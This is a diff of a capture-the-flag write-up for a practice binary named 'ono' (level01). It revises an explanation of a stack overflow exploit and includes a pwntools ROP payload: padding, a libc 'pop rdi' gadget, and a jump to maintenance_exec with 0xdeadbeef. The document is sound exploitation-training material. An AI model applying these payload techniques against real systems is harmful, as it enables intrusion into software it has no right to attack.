@@ -91,6 +91,8 @@ level01@rainfall:~$ ROPgadget --binary ./ono | grep rdi
 
 No pop rdi gadget in the binary...
 
+In fact we can find gadgets in the libc, and the solution is the 2nd below.
+
 So we need to do the same thing, but through a "shellcode" (not shellcode actually cause we will not launch a shell) to put the `0xdeadbeef` value in RDI, and then call the `maintenance_exec` function.
 
 ```shell
@@ -125,26 +127,22 @@ b*0x4013bd # just after read()
 
 ```
 
-Trying everything again without env, to explore in gdb, i get it:
+Trying everything again without env, to explore in gdb, we get it:
 
-env -i bash -c "(python3 injection.py; cat) | /home/level01/ono"
+`env -i bash -c "(python3 injection.py; cat) | /home/level01/ono"`
 
 
 Simpler method with ROP chain that we used from level03 and above:
 
-```shell
-level01@rainfall:~$ python3 -c '
-import sys, struct
-p64 = lambda x: struct.pack("<Q", x)
+```python
+from pwn import *
 
 payload  = b"A" * 72
 payload += p64(0x7ffff7d0c08d)   # pop rdi ; ret
 payload += p64(0xdeadbeef)
 payload += p64(0x401276)         # maintenance_exec
 
-sys.stdout.buffer.write(payload)' > /tmp/test
-
-(cat /tmp/test ; cat) | ./ono
+sys.stdout.buffer.write(payload)
 ```
 
 
